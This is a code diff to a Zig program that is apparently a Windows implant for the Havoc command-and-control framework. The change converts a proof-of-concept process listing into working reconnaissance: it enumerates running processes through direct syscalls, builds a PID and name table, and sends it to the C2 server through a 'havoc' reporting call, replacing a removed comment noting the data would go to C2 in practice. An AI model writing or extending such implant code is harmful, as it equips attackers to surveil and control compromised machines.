@@ -2,6 +2,7 @@ const std = @import("std");
 const syscalls = @import("syscalls.zig");
 const defs = @import("../definitions/definitions.zig");
 const common = @import("../common.zig");
+const havoc = @import("../network/havoc.zig");
 const dbg = common.dbg;
 
 pub fn listProcesses(allocator: std.mem.Allocator) !void {
@@ -35,30 +36,48 @@ pub fn listProcesses(allocator: std.mem.Allocator) !void {
         return error.SyscallFailed;
     }
 
+    var output_list = std.ArrayList(u8).empty;
+    defer output_list.deinit(allocator);
+
+    try output_list.appendSlice(allocator, "PID    | Name\n");
+    try output_list.appendSlice(allocator, "-------|------------------------------\n");
+
     // 2. Parse the buffer
     var offset: usize = 0;
     while (true) {
         const p_info: *defs.SYSTEM_PROCESS_INFORMATION = @ptrCast(@alignCast(buffer[offset..].ptr));
+        const pid = @as(u32, @intCast(@intFromPtr(p_info.UniqueProcessId)));
 
-        const pid = @intFromPtr(p_info.UniqueProcessId);
+        var name_buf: [256]u8 = undefined;
+        var name_len: usize = 0;
 
-        // Trích xuất tên tiến trình (Unicode String)
         if (p_info.ImageName.Buffer) |name_ptr| {
-            // Trong thực tế, ta sẽ gửi data này về C2.
-            // Ở bản PoC này, ta log ra debug console.
-            const name_len = p_info.ImageName.Length / 2;
-            _ = name_ptr;
-            _ = name_len;
-            dbg("[PID: {d: >5}] Name: (Unicode Name)", .{pid});
+            const u16_len = p_info.ImageName.Length / 2;
+            const u16_name = name_ptr[0..u16_len];
+            
+            // Convert UTF-16 to UTF-8
+            var i: usize = 0;
+            while (i < u16_len and i < name_buf.len) : (i += 1) {
+                const c = u16_name[i];
+                name_buf[i] = if (c < 128) @as(u8, @truncate(c)) else '?';
+            }
+            name_len = i;
         } else {
-            dbg("[PID: {d: >5}] Name: [System Idle Process]", .{pid});
+            const idle = "[System Idle Process]";
+            std.mem.copyForwards(u8, &name_buf, idle);
+            name_len = idle.len;
         }
+
+        const line = try std.fmt.allocPrint(allocator, "{d: <6} | {s}\n", .{ pid, name_buf[0..name_len] });
+        defer allocator.free(line);
+        try output_list.appendSlice(allocator, line);
 
         if (p_info.NextEntryOffset == 0) break;
         offset += p_info.NextEntryOffset;
     }
 
-    dbg("Process listing complete.", .{});
+    try havoc.reportTaskOutput(allocator, 0x10, output_list.items);
+    dbg("Process listing complete and reported to C2.", .{});
 }
 
 pub fn findProcessIdByName(allocator: std.mem.Allocator, target_name: []const u8) !?u32 {
